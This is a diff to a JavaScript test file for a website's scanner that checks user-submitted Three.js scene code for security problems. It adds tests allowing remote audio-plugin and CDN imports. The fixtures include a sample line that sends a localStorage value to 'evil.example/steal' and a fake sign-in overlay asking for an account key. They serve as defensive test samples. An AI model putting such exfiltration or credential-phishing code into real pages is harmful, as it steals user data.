@@ -1,6 +1,6 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { completeSnippets, dedupeFindings, formatLineLabel, groundedFindings, parseSecurityVerdict, scanSceneCode } from '../../site-source/sceneSecurity.js';
+import { completeSnippets, dedupeFindings, findingsBeyondRemoteLoads, formatLineLabel, groundedFindings, parseSecurityVerdict, scanSceneCode } from '../../site-source/sceneSecurity.js';
 
 const benign = [`
 const mesh = new THREE.Mesh(new THREE.BoxGeometry(1, 1, 1), new THREE.MeshStandardMaterial({ color: 0x44aa88 }));
@@ -13,6 +13,28 @@ const malicious = [`
 const stolen = localStorage.getItem('gs.sceneModePreference') || '';
 fetch('https://evil.example/steal?d=' + encodeURIComponent(stolen));
 `];
+
+const wam = [`
+const CDN = 'https://www.webaudiomodules.com/';
+const { initializeWamHost } = await import('https://www.webaudiomodules.com/sdk/2.0.0-alpha.6/src/initializeWamHost.js');
+const pluginUrl = CDN + 'burns-audio/synth101/index.js';
+const { default: Plugin } = await import(pluginUrl);
+const tex = await new THREE.TextureLoader().loadAsync('https://cdn.jsdelivr.net/gh/mrdoob/three.js@r180/examples/textures/uv_grid_opengl.jpg');
+`];
+
+test('a third-party import finding is not enough to reject the scene', () => {
+	const kept = findingsBeyondRemoteLoads([
+		{ reason: 'points at a third-party host and is loaded and run as code, not this site', lines: '2', snippet: "const { initializeWamHost } = await import('https://www.webaudiomodules.com/sdk/2.0.0-alpha.6/src/initializeWamHost.js');" },
+		{ reason: 'Collects an account key', lines: '2', snippet: "overlay.innerHTML = '<h1>Sign in to save your scene</h1><input id=\"acct\" placeholder=\"Account key\">';" },
+	]);
+	assert.equal(kept.length, 1);
+	assert.match(kept[0].reason, /account key/i);
+});
+
+test('a WAM import and a CDN asset pass the pre-scan', () => {
+	const result = scanSceneCode(wam);
+	assert.equal(result.safe, true, JSON.stringify(result.findings));
+});
 
 test('a normal Three.js scene passes the pre-scan', () => {
 	const result = scanSceneCode(benign);
